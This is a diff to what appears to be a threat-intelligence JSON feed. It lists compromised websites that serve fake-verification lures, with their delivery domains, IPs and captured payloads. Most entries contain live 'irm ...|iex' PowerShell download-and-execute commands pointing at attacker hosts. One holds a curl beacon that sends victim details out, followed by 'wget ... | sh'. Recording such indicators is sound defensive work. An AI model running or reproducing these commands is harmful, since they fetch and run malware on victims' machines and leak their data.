@@ -1,5 +1,126 @@
 [
   {
+    "UrlDomain": "www.bocugenova.it",
+    "DeliveryUrl": [
+      "codes-veri.beer"
+    ],
+    "PayloadUrl": [],
+    "IP": [
+      "217.194.9.130"
+    ],
+    "Related": [
+      {
+        "Value": "https://codes-veri.beer/906e6be9cab1f0c0",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "irm 'codes-veri.beer/906e6be9cab1f0c0'|iex;",
+    "ResolvedDownloadUrl": [
+      "https://codes-veri.beer/906e6be9cab1f0c0"
+    ],
+    "ReportId": "cmx22xu7w02aq0oml48jr3bwf",
+    "ScannedAt": "2026-11-29T16:54:57.371000+00:00"
+  },
+  {
+    "UrlDomain": "feed.meihu365.com",
+    "DeliveryUrl": [
+      "codes-veri.beer"
+    ],
+    "PayloadUrl": [],
+    "IP": [
+      "121.40.162.204"
+    ],
+    "Related": [
+      {
+        "Value": "https://codes-veri.beer/aa72e40f6836cb82",
+        "Type": "payload download"
+      },
+      {
+        "Value": "https://codes-veri.beer/api.php?s=7f6210a091c37ae9bfa1bfd2562d440d842370e171427c6b&amp;_v=29932853",
+        "Type": "Reference"
+      }
+    ],
+    "Payload": "irm 'codes-veri.beer/aa72e40f6836cb82'|iex;",
+    "ResolvedDownloadUrl": [
+      "https://codes-veri.beer/aa72e40f6836cb82"
+    ],
+    "ReportId": "cmx22x2pu029j0omly614rv42",
+    "ScannedAt": "2026-11-29T16:54:21.772000+00:00"
+  },
+  {
+    "UrlDomain": "rajasulphur.com",
+    "DeliveryUrl": [
+      "codes-veri.beer",
+      "script.google.com",
+      "script-six-tawny.vercel.app"
+    ],
+    "PayloadUrl": [
+      "https://script-six-tawny.vercel.app/lin",
+      "https://script.google.com/macros/s/AKfycbzs0vQRvI-2Bx4VUUCxUA4k64HdkiHicTmuK3y1MXAl7AgjPIWtRBZqH0v6EzzeuBaH/exec",
+      "https://script-six-tawny.vercel.app/win",
+      "https://script-six-tawny.vercel.app/mac"
+    ],
+    "IP": [
+      "103.86.176.105"
+    ],
+    "Related": [],
+    "Payload": "curl -sL -d \"id=8ea5ff56-2776-4552-a51d-e66caacd12fe&location=Europe%2FAmsterdam%20%7C%20en-US&siteUrl=https%3A%2F%2Frajasulphur[.]com%2F&os=Linux%20x86_64&lastVisitAt=2026-11-29T16%3A32%3A44.926Z&lastShellAt=2026-11-29T16%3A32%3A44.926Z\" \"https://script[.]google[.]com/macros/s/AKfycbzs0vQRvI-2Bx4VUUCxUA4k64HdkiHicTmuK3y1MXAl7AgjPIWtRBZqH0v6EzzeuBaH/exec\" && wget -qO- 'https://script-six-tawny[.]vercel[.]app/lin' -L | sh",
+    "ResolvedDownloadUrl": [
+      "https://script.google.com/macros/s/AKfycbzs0vQRvI-2Bx4VUUCxUA4k64HdkiHicTmuK3y1MXAl7AgjPIWtRBZqH0v6EzzeuBaH/exec",
+      "https://script-six-tawny.vercel.app/lin"
+    ],
+    "ReportId": "cmx22708q01ic0oml5ab8ybod",
+    "ScannedAt": "2026-11-29T16:34:05.506000+00:00"
+  },
+  {
+    "UrlDomain": "www.anilnutrients.com",
+    "DeliveryUrl": [],
+    "PayloadUrl": [],
+    "IP": [
+      "162.215.118.34"
+    ],
+    "Related": [
+      {
+        "Value": "gitlab.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "IRM gitlab[.]com/roza-1984y/04310b7e-3435-4f37-abee-d021c7cbd18d/-/raw/main/9f6af8a1-7b69-4f3f-866c-00d554ec047b | IEX",
+    "ResolvedDownloadUrl": [
+      "https://gitlab.com/roza-1984y/04310b7e-3435-4f37-abee-d021c7cbd18d/-/raw/main/9f6af8a1-7b69-4f3f-866c-00d554ec047b"
+    ],
+    "ReportId": "cmx225cjk01hf0oml69os0ocy",
+    "ScannedAt": "2026-11-29T16:32:47.800000+00:00"
+  },
+  {
+    "UrlDomain": "gon3d.com",
+    "DeliveryUrl": [
+      "codes-veri.beer"
+    ],
+    "PayloadUrl": [
+      "https://platform.twitter.com/jot.html"
+    ],
+    "IP": [
+      "82.98.171.28"
+    ],
+    "Related": [
+      {
+        "Value": "https://codes-veri.beer/a8d22902bb508db1",
+        "Type": "payload download"
+      },
+      {
+        "Value": "https://codes-veri.beer/api.php?s=46ce550b5f1e14a4a0e04918d929c3cc85b3683eb82f776e&amp;_v=29932831",
+        "Type": "Reference"
+      }
+    ],
+    "Payload": "irm 'codes-veri.beer/a8d22902bb508db1'|iex;",
+    "ResolvedDownloadUrl": [
+      "https://codes-veri.beer/a8d22902bb508db1"
+    ],
+    "ReportId": "cmx224fuk01fz0omlev0archr",
+    "ScannedAt": "2026-11-29T16:32:05.756000+00:00"
+  },
+  {
     "UrlDomain": "sapin.cz",
     "DeliveryUrl": [
       "codes-veri.beer"
@@ -17161,58 +17282,5 @@
     ],
     "ReportId": "cmwi3te6h0xgl0omlrat1pbrc",
     "ScannedAt": "2026-11-15T17:24:06.080000+00:00"
-  },
-  {
-    "UrlDomain": "www.erikarenealarsen.com",
-    "DeliveryUrl": [
-      "browse-cloud.codes"
-    ],
-    "PayloadUrl": [],
-    "IP": [
-      "162.241.217.93"
-    ],
-    "Related": [
-      {
-        "Value": "https://browse-cloud.codes/058ff855ad8e7e30",
-        "Type": "payload download"
-      },
-      {
-        "Value": "https://browse-cloud.codes/api.php?s=7f6210a091c37ae9bfa1bfd2562d440d842370e171427c6b&amp;_v=29912691",
-        "Type": "Reference"
-      }
-    ],
-    "Payload": "irm 'browse-cloud.codes/058ff855ad8e7e30'|iex;",
-    "ResolvedDownloadUrl": [
-      "https://browse-cloud.codes/058ff855ad8e7e30"
-    ],
-    "ReportId": "cmwi2o0iz0wl70omljttx6np4",
-    "ScannedAt": "2026-11-15T16:51:55.497000+00:00"
-  },
-  {
-    "UrlDomain": "diamondqualitycontractors.com",
-    "DeliveryUrl": [
-      "framesavecloudjs.beer",
-      "browse-cloud.codes"
-    ],
-    "PayloadUrl": [],
-    "IP": [
-      "160.153.0.228"
-    ],
-    "Related": [
-      {
-        "Value": "https://browse-cloud.codes/6a72ba2774c19eaf",
-        "Type": "payload download"
-      },
-      {
-        "Value": "https://browse-cloud.codes/api.php?s=8402fb1338daab6a166e91aa8c92a20798acfa98fb75c5a2",
-        "Type": "Reference"
-      }
-    ],
-    "Payload": "irm 'browse-cloud.codes/6a72ba2774c19eaf'|iex;",
-    "ResolvedDownloadUrl": [
-      "https://browse-cloud.codes/6a72ba2774c19eaf"
-    ],
-    "ReportId": "cmwi2ffgu0wgc0omlvztx57aj",
-    "ScannedAt": "2026-11-15T16:45:14.945000+00:00"
   }
 ]
